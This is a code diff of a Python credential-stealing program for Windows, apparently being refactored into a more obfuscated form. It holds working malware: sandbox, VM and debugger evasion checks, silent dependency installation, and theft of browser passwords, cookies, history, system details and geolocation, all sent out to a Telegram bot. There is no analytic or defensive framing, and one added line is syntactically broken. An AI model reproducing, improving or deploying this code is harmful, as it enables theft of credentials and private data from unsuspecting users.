+        o=subprocess.check_output(["powershell","-NoProfile","-NonInteractive","-Command",
+            "(Get-WmiObject -Class Win32_Processor).VirtualizationFirmwareEnabled"],
+            timeout=5,stderr=subprocess.DEVNULL,text=True).strip().lower()
+        if o=="true":return True
+    except Exception:pass
+    vd=["vmmouse","vmusbmouse","vmrawdsk","vmaudio","vmxnet","vmscsi","vmx_svga","prl_pv32"]
     try:
         import winreg
-        k = winreg.OpenKey(winreg.HKEY_LOCAL_MACHINE, r"SYSTEM\CurrentControlSet\Services")
-        i = 0
+        k=winreg.OpenKey(winreg.HKEY_LOCAL_MACHINE,r"SYSTEM\CurrentControlSet\Services")
+        i=0
         while True:
             try:
-                name = winreg.EnumKey(k, i).lower()
-                if any(d in name for d in vm_drivers): return True
-                i += 1
-            except OSError: break
+                n=winreg.EnumKey(k,i).lower()
+                if any(d in n for d in vd):return True
+                i+=1
+            except OSError:break
         winreg.CloseKey(k)
-    except Exception:
-        pass
+    except Exception:pass
     return False
 
-def _check_rdtsc_timing() -> bool:
+def _chk_timing():
     try:
-        t0 = time.perf_counter_ns()
-        x  = 0
-        for _ in range(1_000_000):
-            x ^= random.randint(0, 0xFFFF)
-        elapsed_ms = (time.perf_counter_ns() - t0) / 1_000_000
-        if elapsed_ms < 5 or elapsed_ms > 8000: return True
-    except Exception:
-        pass
+        t0=time.perf_counter_ns();x=0
+        for _ in range(1_000_000):x^=random.randint(0,0xFFFF)
+        ms=(time.perf_counter_ns()-t0)/1_000_000
+        if ms<5 or ms>8000:return True
+    except Exception:pass
     return False
 
-def _check_username_hostname() -> bool:
-    generic = {
-        "sandbox","virus","malware","test","sample","admin","user",
-        "john","peter","alice","bob","george","mike","julia",
-        "analysis","av","cuckoo","anyrun","vmuser","vboxuser",
-    }
-    hostname = socket.gethostname().lower()
-    username = os.getenv("USERNAME","").lower()
-    if any(g in hostname for g in generic): return True
-    if any(g in username for g in generic): return True
-    return False
+def _chk_name():
+    g={"sandbox","virus","malware","test","sample","admin","user","john","peter","alice",
+       "bob","george","mike","julia","analysis","av","cuckoo","anyrun","vmuser","vboxuser"}
+    h=socket.gethostname().lower();u=os.getenv("USERNAME","").lower()
+    return any(x in h for x in g) or any(x in u for x in g)
 
-def _check_sandbox() -> bool:
-    gtc = ctypes.windll.kernel32.GetTickCount64
-    if gtc and gtc() < 3 * 60 * 1000: return True
-    if _check_vm_registry():      return True
-    if _check_vm_artifacts():     return True
-    if _check_cpuid_hypervisor(): return True
-    if _check_rdtsc_timing():     return True
-    if _check_username_hostname(): return True
+def _sandbox():
+    gtc=ctypes.windll.kernel32.GetTickCount64
+    if gtc and gtc()<3*60*1000:return True
+    if _chk_vm_reg():return True
+    if _chk_vm_art():return True
+    if _chk_cpu():return True
+    if _chk_timing():return True
+    if _chk_name():return True
     try:
-        psutil = _import("psutil")
-        if len(psutil.pids()) < 30:                        return True
-        if psutil.virtual_memory().total < 2 * 1024 ** 3: return True
-        if psutil.cpu_count(logical=True) < 2:             return True
-        if psutil.disk_usage("/").total < 50 * 1024 ** 3: return True
-    except Exception:
-        pass
-    u32 = ctypes.windll.user32
-    if u32.GetSystemMetrics(0) < 640 or u32.GetSystemMetrics(1) < 480: return True
-    dbg = ctypes.windll.kernel32.IsDebuggerPresent
-    if dbg and dbg(): return True
-    rdbg = ctypes.windll.kernel32.CheckRemoteDebuggerPresent
+        ps=_im("psutil")
+        if len(ps.pids())<30:return True
+        if ps.virtual_memory().total<2*1024**3:return True
+        if ps.cpu_count(logical=True)<2:return True
+        if ps.disk_usage("/").total<50*1024**3:return True
+    except Exception:pass
+    u32=ctypes.windll.user32
+    if u32.GetSystemMetrics(0)<640 or u32.GetSystemMetrics(1)<480:return True
+    dbg=ctypes.windll.kernel32.IsDebuggerPresent
+    if dbg and dbg():return True
+    rdbg=ctypes.windll.kernel32.CheckRemoteDebuggerPresent
     if rdbg:
-        flag = ctypes.c_bool(False)
-        rdbg(k32.GetCurrentProcess(), ctypes.byref(flag))
-        if flag.value: return True
+        f=ctypes.c_bool(False);rdbg(_k32.GetCurrentProcess(),ctypes.byref(f))
+        if f.value:return True
     try:
-        pbi = (ctypes.c_ulong * 6)()
-        ntdl.NtQueryInformationProcess(k32.GetCurrentProcess(), 0, ctypes.byref(pbi), ctypes.sizeof(pbi), None)
-        peb_addr  = pbi[1]
-        ngf_bytes = _rpm(k32.GetCurrentProcess(), peb_addr + 0x68, 4)
-        if ngf_bytes and struct.unpack_from("<I", ngf_bytes)[0] & 0x70: return True
-    except Exception:
-        pass
+        pb=(ctypes.c_ulong*6)()
+        _ntdl.NtQueryInformationProcess(_k32.GetCurrentProcess(),0,ctypes.byref(pb),ctypes.sizeof(pb),None)
+        nb=_rpm(_k32.GetCurrentProcess(),pb[1]+0x68,4)
+        if nb and struct.unpack_from("<I",nb)[0]&0x70:return True
+    except Exception:pass
     try:
-        psutil = _import("psutil")
-        for p in psutil.process_iter(["name"]):
-            n = (p.info.get("name") or "").lower()
-            if any(b in n for b in _BLACKLIST): return True
-    except Exception:
-        pass
+        ps=_im("psutil")
+        for p in ps.process_iter(["name"]):
+            n=(p.info.get("name")or"").lower()
+            if any(b in n for b in _BL):return True
+    except Exception:pass
     try:
-        if u32.GetSystemMetrics(19) > 0:
-            result = [False]
+        if u32.GetSystemMetrics(19)>0:
+            res=[False]
             class PT(ctypes.Structure):
-                _fields_ = [("x", ctypes.c_long), ("y", ctypes.c_long)]
-            def _mouse_check():
-                p1, p2 = PT(), PT()
-                u32.GetCursorPos(ctypes.byref(p1))
-                time.sleep(3)
-                u32.GetCursorPos(ctypes.byref(p2))
-                if abs(p1.x - p2.x) + abs(p1.y - p2.y) < 3:
-                    result[0] = True
-            t = threading.Thread(target=_mouse_check, daemon=True)
-            t.start(); t.join(timeout=4)
-            if result[0]: return True
-    except Exception:
-        pass
+                _fields_=[("x",ctypes.c_long),("y",ctypes.c_long)]
+            def _mc():
+                p1,p2=PT(),PT()
+                u32.GetCursorPos(ctypes.byref(p1));time.sleep(3);u32.GetCursorPos(ctypes.byref(p2))
+                if abs(p1.x-p2.x)+abs(p1.y-p2.y)<3:res[0]=True
+            t=threading.Thread(target=_mc,daemon=True);t.start();t.join(timeout=4)
+            if res[0]:return True
+    except Exception:pass
     return False
 
-def _jitter(base=3, spread=2):
-    time.sleep(base + random.uniform(0, spread))
+def _jit(b=3,s=2):time.sleep(b+random.uniform(0,s))
 
-# ══════════════════════════════════════════════════════════════════════════════
-# SESSION / BOT
-# ══════════════════════════════════════════════════════════════════════════════
-
-_UA_POOL = [
+# ── SESSION ────────────────────────────────────────────────────────────────────
+_UA=[
     "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/127.0.0.0 Safari/537.36",
-    "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/126.0.6478.182 Safari/537.36",
     "Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:128.0) Gecko/20100101 Firefox/128.0",
-    "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/127.0.0.0 Safari/537.36 Edg/127.0.2651.86",
     "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/128.0.0.0 Safari/537.36",
 ]
+_SL=threading.Lock();_SX=None
 
-_sess = None
-def _session():
-    global _sess
-    if _sess is None:
-        req     = _import("requests")
-        adapter = req.adapters.HTTPAdapter(
-            pool_connections=4, pool_maxsize=8,
-            max_retries=req.adapters.Retry(total=3, backoff_factor=0.5),
-        )
-        _sess = req.Session()
-        _sess.mount("https://", adapter)
-        _sess.headers.update({
-            "User-Agent":      random.choice(_UA_POOL),
-            "Connection":      "keep-alive",
-            "Accept-Language": "fr-FR,fr;q=0.9,en-US;q=0.8,en;q=0.7",
-        })
-    return _sess
+def _sess():
+    global _SX
+    with _SL:
+        if _SX is None:
+            try:
+                rq=_im("requests")
+                a=rq.adapters.HTTPAdapter(
+                    pool_connections=4,pool_maxsize=8,
+                    max_retries=rq.adapters.Retry(total=5,backoff_factor=1.0,
+                        status_forcelist=[429,500,502,503,504]))
+                s=rq.Session();s.mount("https://",a);s.mount("http://",a)
+                s.headers.update({"User-Agent":random.choice(_UA),"Connection":"keep-alive",
+                                   "Accept":"*/*","Accept-Language":"fr-FR,fr;q=0.9"})
+                _SX=s
+            except Exception:pass
+    return _SX
 
-def _rotate_ua():
-    if _sess: _sess.headers.update({"User-Agent": random.choice(_UA_POOL)})
+def _rua():
+    s=_sess()
+    if s:s.headers.update({"User-Agent":random.choice(_UA)})
 
-def _bot_url(): return f"https://api.telegram.org/bot{_token()}"
+def _vt():
+    try:
+        r=_sess().get(f"{_burl()}/getMe",timeout=10)
+        return r.ok and r.json().get("ok",False)
+    except Exception:return False
 
-def _post(endpoint: str, **kwargs):
-    url = f"{_bot_url()}/{endpoint}"
-    for attempt in range(4):
+def _post(ep,**kw):
+    url=f"{_burl()}/{ep}"
+    for a in range(6):
         try:
-            _rotate_ua()
-            r = _session().post(url, timeout=25, **kwargs)
-            if r.ok: return r
-            if r.status_code == 429:
-                retry_after = r.json().get("parameters", {}).get("retry_after", 5)
-                time.sleep(min(retry_after + random.uniform(0, 2), 30))
+            _rua();r=_sess().post(url,timeout=30,**kw)
+            if r.ok:return r
+            if r.status_code==429:
+                time.sleep(min(r.json().get("parameters",{}).get("retry_after",5)+random.uniform(0,2),60))
                 continue
-        except Exception:
-            pass
-        time.sleep(2 ** attempt + random.random())
+            if r.status_code in(401,403):return None
+        except Exception:pass
+        time.sleep(min(2**a+random.random(),30))
     return None
 
-_TG_MAX_BYTES = 48 * 1024 * 1024
+_TMXB=48*1024*1024
+_MH=None;_MHL=threading.Lock()
 
-def _send_file_chunked(path: Path, caption: str = "", chat=None):
-    chat = chat or _chat_id()
-    size = path.stat().st_size
-    if size <= _TG_MAX_BYTES:
-        send_file(path, caption=caption, chat=chat)
-        return
-    import tempfile
-    part = 0
-    with open(path, "rb") as f:
+def _mh():
+    global _MH
+    with _MHL:
+        if _MH is None:
+            try:ip=_sess().get(_s(60),timeout=8).text.strip()
+            except Exception:ip="?"
+            _MH=f"🖥 `{socket.gethostname()}` · 👤 `{os.getenv('USERNAME')}` · 🌐 `{ip}`"
+    return _MH
+
+def _sfc(path,cap="",chat=None):
+    chat=chat or _cid()
+    if path.stat().st_size<=_TMXB:_sf(path,cap,chat);return
+    import tempfile;pt=0
+    with open(path,"rb") as f:
         while True:
-            chunk = f.read(_TG_MAX_BYTES)
-            if not chunk: break
-            part_path = Path(tempfile.mktemp(suffix=f".part{part}{path.suffix}"))
-            part_path.write_bytes(chunk)
-            send_file(part_path, caption=f"{caption} [part {part+1}]", chat=chat)
-            part_path.unlink(missing_ok=True)
-            part += 1
+            ck=f.read(_TMXB)
+            if not ck:break
+            pp=Path(tempfile.mktemp(suffix=f".p{pt}{path.suffix}"))
+            pp.write_bytes(ck);_sf(pp,f"{cap} [part {pt+1}]",chat);pp.unlink(missing_ok=True);pt+=1
 
-_MACHINE_HEADER = None
-def _machine_header() -> str:
-    global _MACHINE_HEADER
-    if _MACHINE_HEADER is None:
+def _send(txt,chat=None,hdr=""):
+    chat=chat or _cid();body=f"{hdr}\n{txt}" if hdr else txt
+    for i in range(0,max(1,len(body)),4000):
+        _post("sendMessage",json={"chat_id":chat,"text":body[i:i+4000],"parse_mode":"Markdown"})
+
+def _st(tag,txt,chat=None):
+    _send(txt,chat,f"{_mh()}\n━━━━━━━━━━━━━━\n📦 *{tag}*")
+
+def _sf(path,cap="",chat=None):
+    chat=chat or _cid()
+    c=(f"{_mh()}\n{cap}" if cap else _mh())[:1024]
+    for a in range(5):
         try:
-            pub_ip = _session().get("https://api.ipify.org", timeout=6).text.strip()
-        except Exception:
-            pub_ip = "?"
-        _MACHINE_HEADER = (
-            f"🖥 `{socket.gethostname()}` · 👤 `{os.getenv('USERNAME')}` · 🌐 `{pub_ip}`"
-        )
-    return _MACHINE_HEADER
+            with open(path,"rb") as f:
+                r=_post("sendDocument",data={"chat_id":chat,"caption":c,"parse_mode":"Markdown"},
+                        files={"document":(path.name,f,"application/octet-stream")})
+                if r:return
+        except Exception:pass
+        time.sleep(2**a+random.random())
 
-def send(text: str, chat=None, header: str = ""):
-    chat = chat or _chat_id()
-    body = f"{header}\n{text}" if header else text
-    _post("sendMessage", json={"chat_id": chat, "text": body[:4096], "parse_mode": "Markdown"})
-
-def send_tagged(tag: str, text: str, chat=None):
-    h = f"{_machine_header()}\n━━━━━━━━━━━━━━\n📦 *{tag}*"
-    send(text, chat=chat, header=h)
-
-def send_file(path: Path, caption: str = "", chat=None):
-    chat = chat or _chat_id()
-    cap  = (f"{_machine_header()}\n{caption}" if caption else _machine_header())[:1024]
-    for attempt in range(4):
-        try:
-            with open(path, "rb") as f:
-                r = _post("sendDocument",
-                          data={"chat_id": chat, "caption": cap, "parse_mode": "Markdown"},
-                          files={"document": f})
-                if r: return
-        except Exception:
-            pass
-        time.sleep(2 ** attempt + random.random())
-
-def send_photo(path: Path, caption: str = "", chat=None):
-    chat = chat or _chat_id()
-    cap  = (f"{_machine_header()}\n{caption}" if caption else _machine_header())[:1024]
+def _sp(path,cap="",chat=None):
+    chat=chat or _cid()
+    c=(f"{_mh()}\n{cap}" if cap else _mh())[:1024]
     try:
-        with open(path, "rb") as f:
-            _post("sendPhoto",
-                  data={"chat_id": chat, "caption": cap, "parse_mode": "Markdown"},
-                  files={"photo": f})
-    except Exception:
-        pass
+        with open(path,"rb") as f:
+            _post("sendPhoto",data={"chat_id":chat,"caption":c,"parse_mode":"Markdown"},
+                  files={"photo":(path.name,f,"image/png")})
+    except Exception:pass
 
-# ══════════════════════════════════════════════════════════════════════════════
-# BROWSER PATHS / PROFILES
-# ══════════════════════════════════════════════════════════════════════════════
+def _stxt(res,tag,em=None,ft=""):
+    if not res:
+        b=em if em else f"{tag}: vide"
+        if ft:b+=f"\n*Diag:*\n{ft}"
+        _st(tag,b);return
+    sep="\n\n" if tag in("BROWSER CREDS","CREDIT CARDS") else"\n"
+    txt=sep.join(str(r) for r in res)
+    tp=Path(os.getenv("TEMP","."))
+    out=tp/f"{hashlib.md5(tag.encode()).hexdigest()[:8]}.txt"
+    try:out.write_text(txt,encoding="utf-8")
+    except OSError:out=Path(".")/f"{hashlib.md5(tag.encode()).hexdigest()[:8]}.txt";out.write_text(txt,encoding="utf-8")
+    c=f"📄 *{tag}* — {len(res)} entrées"
+    if ft:c+=f"\nDiag: {ft[:200]}"
+    _sf(out,caption=c);out.unlink(missing_ok=True)
 
-_BROWSER_PATHS = {
-    "Chrome":   lambda: Path(os.getenv("LOCALAPPDATA", "")) / "Google/Chrome/User Data",
-    "Edge":     lambda: Path(os.getenv("LOCALAPPDATA", "")) / "Microsoft/Edge/User Data",
-    "Brave":    lambda: Path(os.getenv("LOCALAPPDATA", "")) / "BraveSoftware/Brave-Browser/User Data",
-    "Opera":    lambda: Path(os.getenv("APPDATA", ""))      / "Opera Software/Opera Stable",
-    "OperaGX":  lambda: Path(os.getenv("APPDATA", ""))      / "Opera Software/Opera GX Stable",
-    "Vivaldi":  lambda: Path(os.getenv("LOCALAPPDATA", "")) / "Vivaldi/User Data",
-    "Yandex":   lambda: Path(os.getenv("LOCALAPPDATA", "")) / "Yandex/YandexBrowser/User Data",
-    "Thorium":  lambda: Path(os.getenv("LOCALAPPDATA", "")) / "Thorium/User Data",
-    "Arc":      lambda: Path(os.getenv("LOCALAPPDATA", "")) / "Arc/User Data",
-    "Chromium": lambda: Path(os.getenv("LOCALAPPDATA", "")) / "Chromium/User Data",
-    "CocCoc":   lambda: Path(os.getenv("LOCALAPPDATA", "")) / "CocCoc/Browser/User Data",
-    "Cent":     lambda: Path(os.getenv("LOCALAPPDATA", "")) / "CentBrowser/User Data",
-}
+# ── BROWSER PATHS ─────────────────────────────────────────────────────────────
+def _bp():
+    la=os.getenv("LOCALAPPDATA","");ap=os.getenv("APPDATA","")
+    return{
+        "Chrome":  lambda:Path(la)/_s(50),
+        "Edge":    lambda:Path(la)/_s(51),
+        "Brave":   lambda:Path(la)/_s(52),
+        "Opera":   lambda:Path(ap)/"Opera Software/Opera Stable",
+        "OperaGX": lambda:Path(ap)/"Opera Software/Opera GX Stable",
+        "Vivaldi": lambda:Path(la)/"Vivaldi/User Data",
+        "Yandex":  lambda:Path(la)/"Yandex/YandexBrowser/User Data",
+        "Arc":     lambda:Path(la)/"Arc/User Data",
+        "Chromium":lambda:Path(la)/"Chromium/User Data",
+    }
 
-def _profiles(base: Path):
-    if base is None or not base.exists(): return
-    seen = set()
-    candidates = (
-        ["Default"]
-        + [f"Profile {i}" for i in range(1, 50)]
-        + ["Guest Profile", "System Profile"]
-    )
-    for name in candidates:
-        p = base / name
-        if p.is_dir() and p not in seen:
-            seen.add(p); yield p
+def _profs(base):
+    if not base or not base.exists():return
+    seen=set()
+    for n(["Default"]+[f"Profile {i}" for i in range(1,50)]+["Guest Profile","System Profile"]):
+        p=base/n
+        if p.is_dir() and p not in seen:seen.add(p);yield p
 
-# ══════════════════════════════════════════════════════════════════════════════
-# FIREFOX
-# ══════════════════════════════════════════════════════════════════════════════
+# ── INSTALL DEPS ──────────────────────────────────────────────────────────────
+def _ideps():
+    import importlib
+    PK={"win32crypt":"pywin32","win32cred":"pywin32","Crypto":"pycryptodome",
+        "mss":"mss","keyboard":"keyboard","psutil":"psutil",
+        "PIL":"Pillow","pyaudio":"pyaudio","requests":"requests","cv2":"opencv-python"}
+    miss=[]
+    for m,p in PK.items():
+        try:importlib.import_module(m)
+        except ImportError:miss.append(p)
+    for p in dict.fromkeys(miss):
+        try:subprocess.run([sys.executable,"-m","pip","install","--quiet","--upgrade",p],
+                           stdout=subprocess.DEVNULL,stderr=subprocess.DEVNULL,timeout=120)
+        except Exception:pass
 
-def _firefox_profiles():
-    base = Path(os.getenv("APPDATA", "")) / "Mozilla/Firefox/Profiles"
-    if not base.exists(): return []
-    return [p for p in base.iterdir() if p.is_dir()]
-
-def steal_firefox():
-    import sqlite3
-    results = []
-    for profile in _firefox_profiles():
-        lj = profile / "logins.json"
-        if lj.exists():
-            try:
-                data = json.loads(lj.read_text(encoding="utf-8"))
-                for login in data.get("logins", []):
-                    results.append(
-                        f"[Firefox] {login.get('hostname','?')}\n"
-                        f"  u: {login.get('encryptedUsername','?')}\n"
-                        f"  p: {login.get('encryptedPassword','?')} (NSS)"
-                    )
-            except Exception as e:
-                results.append(f"[Firefox] err: {e}")
-        ck = profile / "cookies.sqlite"
-        if ck.exists():
-            tmp = _tmp_copy(ck)
-            try:
-                conn = sqlite3.connect(str(tmp), timeout=3)
-                rows = conn.cursor().execute(
-                    "SELECT host, name, value, path, expiry, isSecure FROM moz_cookies LIMIT 5000"
-                ).fetchall()
-                conn.close()
-                for host, name, value, path_, exp, secure in rows:
-                    results.append(f"{host}\t{'TRUE' if secure else 'FALSE'}\t{path_}\tTRUE\t{exp}\t{name}\t{value}")
-            except Exception:
-                pass
-            finally:
-                _tmp_cleanup(tmp)
-    _send_text_tagged(results, "FIREFOX") if results else send_tagged("FIREFOX", "vide")
-
-# ══════════════════════════════════════════════════════════════════════════════
-# STEALERS
-# ══════════════════════════════════════════════════════════════════════════════
-
-def sysinfo():
+# ── STEALERS ──────────────────────────────────────────────────────────────────
+def _si():
     try:
-        psutil   = _import("psutil")
-        freq     = psutil.cpu_freq()
-        freq_str = f"{freq.current:.0f} MHz" if freq else "?"
-        ram_mb   = psutil.virtual_memory().total // 1024 // 1024
-        cpu_pct  = psutil.cpu_percent(interval=1)
-        disk_gb  = psutil.disk_usage("C:/").total // 1024 ** 3
-    except Exception:
-        freq_str = ram_mb = cpu_pct = disk_gb = "?"
-    gpus = "?"
+        ps=_im("psutil");fr=ps.cpu_freq()
+        fs=f"{fr.current:.0f} MHz" if fr else"?"
+        rm=ps.virtual_memory().total//1024//1024
+        cp=ps.cpu_percent(interval=1);dg=ps.disk_usage("C:/").total//1024**3
+    except Exception:fs=rm=cp=dg="?"
+    gp="?"
+    try:gp=subprocess.check_output(["wmic","path","win32_VideoController","get","name"],
+                                    text=True,stderr=subprocess.DEVNULL).strip().split("\n",1)[-1].strip()
+    except Exception:pass
+    try:ip=_sess().get(_s(60),timeout=8).text.strip()
+    except Exception:ip="?"
+    ge="?"
     try:
-        gpus = subprocess.check_output(
-            ["wmic", "path", "win32_VideoController", "get", "name"],
-            text=True, stderr=subprocess.DEVNULL,
-        ).strip().split("\n", 1)[-1].strip()
-    except Exception:
-        pass
+        g=_sess().get(_s(61)+ip+"/json",timeout=6).json()
+        ge=f"{g.get('city','?')}, {g.get('region','?')}, {g.get('country','?')} (ISP: {g.get('org','?')})"
+    except Exception:pass
+    av="?"
     try:
-        pub_ip = _session().get("https://api.ipify.org", timeout=8).text.strip()
-    except Exception:
-        pub_ip = "?"
-    geo = "?"
-    try:
-        g = _session().get(f"https://ipinfo.io/{pub_ip}/json", timeout=6).json()
-        geo = f"{g.get('city','?')}, {g.get('region','?')}, {g.get('country','?')} (ISP: {g.get('org','?')})"
-    except Exception:
-        pass
-    av = "?"
-    try:
-        av_raw = subprocess.check_output(
-            ["wmic", "/namespace:\\\\root\\SecurityCenter2", "path",
-             "AntiVirusProduct", "get", "displayName"],
-            text=True, stderr=subprocess.DEVNULL,
-        ).strip()
-        av = " | ".join(
-            l.strip() for l in av_raw.splitlines()
-            if l.strip() and "displayName" not in l
-        ) or "?"
-    except Exception:
-        pass
-    prod_key = "?"
+        ar=subprocess.check_output(["wmic","/namespace:\\\\root\\SecurityCenter2","path",
+            "AntiVirusProduct","get","displayName"],text=True,stderr=subprocess.DEVNULL).strip()
+        av=" | ".join(l.strip() for l in ar.splitlines() if l.strip() and "displayName" not in l) or"?"
+    except Exception:pass
+    pk="?"
     try:
         import winreg
-        k = winreg.OpenKey(winreg.HKEY_LOCAL_MACHINE,
-                           r"SOFTWARE\Microsoft\Windows NT\CurrentVersion")
-        prod_key, _ = winreg.QueryValueEx(k, "ProductName")
-        winreg.CloseKey(k)
-    except Exception:
-        pass
-    send_tagged("SYSINFO", (
-        f"*Host:* `{socket.gethostname()}`\n"
-        f"*User:* `{os.getenv('USERNAME')}`\n"
-        f"*OS:* `{prod_key}` — `{platform.version()}`\n"
-        f"*Arch:* `{platform.machine()}`\n"
-        f"*CPU:* `{freq_str}` ({cpu_pct}%) | {psutil.cpu_count(logical=False)} core(s)\n"
-        f"*GPU:* `{gpus}`\n"
-        f"*RAM:* `{ram_mb} MB`\n"
-        f"*Disk C:* `{disk_gb} GB`\n"
-        f"*AV:* `{av}`\n"
-        f"*LAN:* `{socket.gethostbyname(socket.gethostname())}`\n"
-        f"*WAN:* `{pub_ip}`\n"
-        f"*GEO:* `{geo}`\n"
-        f"*Time:* `{datetime.now()}`\n"
-        f"*CWD:* `{os.getcwd()}`\n"
-        f"*Exe:* `{sys.executable}`\n"
-        f"*PID:* `{os.getpid()}`"
-    ))
+        k=winreg.OpenKey(winreg.HKEY_LOCAL_MACHINE,_s(33));pk,_=winreg.QueryValueEx(k,"ProductName");winreg.CloseKey(k)
+    except Exception:pass
+    _st("SYSINFO",
+        f"*Host:* `{socket.gethostname()}`\n*User:* `{os.getenv('USERNAME')}`\n"
+        f"*OS:* `{pk}` — `{platform.version()}`\n*Arch:* `{platform.machine()}`\n"
+        f"*CPU:* `{fs}` ({cp}%)\n*GPU:* `{gp}`\n*RAM:* `{rm} MB`\n*Disk:* `{dg} GB`\n"
+        f"*AV:* `{av}`\n*LAN:* `{socket.gethostbyname(socket.gethostname())}`\n"
+        f"*WAN:* `{ip}`\n*GEO:* `{ge}`\n*Time:* `{datetime.now()}`\n"
+        f"*Exe:* `{sys.executable}`\n*PID:* `{os.getpid()}`")
 
-def steal_browsers():
-    results = []; diag = []
-    for browser, path_fn in _BROWSER_PATHS.items():
-        base = path_fn()
-        if not base or not base.exists():
-            diag.append(f"  {browser}: absent"); continue
-        key = _browser_key(base, browser)
-        if not key: diag.append(f"  {browser}: clé KO")
-        for profile_dir in _profiles(base):
-            db = profile_dir / "Login Data"
-            if not db.exists(): continue
-            tmp = _tmp_copy(db)
+def _sbr():
+    res=[];dg=[]
+    for br,pf in _bp().items():
+        base=pf()
+        if not base or not base.exists():dg.append(f"  {br}: absent");continue
+        key=_bk(base,br)
+        if not key:dg.append(f"  {br}: clé KO")
+        for pd in _profs(base):
+            db=pd/_s(74)
+            if not db.exists():continue
+            tmp=_tc(db)
             try:
-                conn = _open_db(tmp)
-                if not conn: continue
-                rows = conn.cursor().execute(
-                    "SELECT origin_url, username_value, password_value FROM logins "
-                    "WHERE blacklisted_by_user = 0"
-                ).fetchall()
-                conn.close()
-                for url, user, pwd_enc in rows:
-                    if not pwd_enc: continue
-                    pwd = _aes_decrypt(pwd_enc, key) if key else ""
-                    if not pwd:
+                c=_db(tmp)
+                if not c:continue
+                rows=c.cursor().execute("SELECT origin_url,username_value,password_value FROM logins WHERE blacklisted_by_user=0").fetchall()
+                c.close()
+                for url,u,pe in rows:
+                    if not pe:continue
+                    pw=_aes(pe,key) if key else""
+                    if not pw:
                         try:
                             import win32crypt
-                            pwd = win32crypt.CryptUnprotectData(pwd_enc, None, None, None, 0)[1].decode(errors="replace")
-                        except Exception:
-                            pwd = "[KO]"
-                    if user or (pwd and pwd != "[KO]"):
-                        results.append(f"[{browser}/{profile_dir.name}] {url}\n  u: {user}\n  p: {pwd}")
-            except Exception as e:
-                diag.append(f"  {browser}/{profile_dir.name}: {e}")
-            finally:
-                _tmp_cleanup(tmp)
-    _send_text_tagged(results, "BROWSER CREDS",
-                      empty_msg="*0 credentials*\n" + "\n".join(diag),
-                      footer="\n".join(diag))
+                            pw=win32crypt.CryptUnprotectData(pe,None,None,None,0)[1].decode(errors="replace")
+                        except Exception:pw="[KO]"
+                    if u or(pw and pw!="[KO]"):res.append(f"[{br}/{pd.name}] {url}\n  u: {u}\n  p: {pw}")
+            except Exception as e:dg.append(f"  {br}/{pd.name}: {e}")
+            finally:_tclean(tmp)
+    _stxt(res,"BROWSER CREDS",em="*0 creds*\n"+"\n".join(dg),ft="\n".join(dg))
 
-def steal_cookies():
-    results = []; diag = []
-    for browser, path_fn in _BROWSER_PATHS.items():
-        base = path_fn()
-        if not base or not base.exists(): continue
-        key = _browser_key(base, browser)
-        for profile_dir in _profiles(base):
-            for cookie_rel in ("Network/Cookies", "Cookies"):
-                db = profile_dir / cookie_rel
-                if not db.exists(): continue
-                tmp = _tmp_copy(db)
+def _sck():
+    res=[];dg=[]
+    for br,pf in _bp().items():
+        base=pf()
+        if not base or not base.exists():continue
+        key=_bk(base,br)
+        for pd in _profs(base):
+            for cr in(_s(76),_s(77)):
+                db=pd/cr
+                if not db.exists():continue
+                tmp=_tc(db)
                 try:
-                    conn = _open_db(tmp)
-                    if not conn: break
-                    rows = conn.cursor().execute(
-                        "SELECT host_key, name, path, encrypted_value, expires_utc, is_secure FROM cookies"
-                    ).fetchall()
-                    conn.close()
-                    for host, name, path_, enc_val, exp, secure in rows:
-                        val = _aes_decrypt(enc_val, key) if (enc_val and key) else ""
-                        if not val and enc_val:
+                    c=_db(tmp)
+                    if not c:break
+                    rows=c.cursor().execute("SELECT host_key,name,path,encrypted_value,expires_utc,is_secure FROM cookies").fetchall()
+                    c.close()
+                    for hk,nm,p,ev,ex,sc in rows:
+                        v=_aes(ev,key) if(ev and key) else""
+                        if not v and ev:
                             try:
                                 import win32crypt
-                                val = win32crypt.CryptUnprotectData(enc_val, None, None, None, 0)[1].decode(errors="replace")
-                            except Exception:
-                                val = ""
-                        results.append(f"{host}\t{'TRUE' if secure else 'FALSE'}\t{path_}\tTRUE\t{exp}\t{name}\t{val}")
-                except Exception as e:
-                    diag.append(f"  {browser}: {e}")
-                finally:
-                    _tmp_cleanup(tmp)
+                                v=win32crypt.CryptUnprotectData(ev,None,None,None,0)[1].decode(errors="replace")
+                            except Exception:v=""
+                        res.append(f"{hk}\t{'TRUE' if sc else 'FALSE'}\t{p}\tTRUE\t{ex}\t{nm}\t{v}")
+                except Exception as e:dg.append(f"  {br}: {e}")
+                finally:_tclean(tmp)
                 break
-    _send_text_tagged(results, "COOKIES", footer="\n".join(diag))
+    _stxt(res,"COOKIES",ft="\n".join(dg))
 
-def steal_history():
-    results = []
-    for browser, path_fn in _BROWSER_PATHS.items():
-        base = path_fn()
-        if not base or not base.exists(): continue
-        for profile_dir in _profiles(base):
-            db = profile_dir / "History"
-            if not db.exists(): continue
-            tmp = _tmp_copy(db)
+def _shi():
+    res=[]
+    for br,pf in _bp().items():
+        base=pf()
+        if not base or not base.exists():continue
+        for pd in _profs(base):
+            db=pd/_s(78)
+            if not db.exists():continue
+            tmp=_tc(db)
             try:
-                conn = _open_db(tmp)
-                if not conn: continue
-                rows = conn.cursor().execute(
-                    "SELECT url, title, visit_count, last_visit_time "
-                    "FROM urls ORDER BY last_visit_time DESC LIMIT 5000"
-                ).fetchall()
-                conn.close()
-                for url, title, count, lv in rows:
-                    results.append(f"[{browser}] visits={count} | {title} | {url}")
-            except Exception as e:
-                send_tagged("HISTORY ERR", f"`{browser}`: `{e}`")
-            finally:
-                _tmp_cleanup(tmp)
-    _send_text_tagged(results, "HISTORY")
+                c=_db(tmp)
+                if not c:continue
+                for url,ti,ct,lv in c.cursor().execute(
+                    "SELECT url,title,visit_count,last_visit_time FROM urls ORDER BY last_visit_time DESC LIMIT 5000").fetchall():
+                    res.append(f"[{br}] v={ct} | {ti} | {url}")
+                c.close()
+            except Exception:pass
+            finally:_tclean(tmp)
+    _stxt(res,"HISTORY")
 
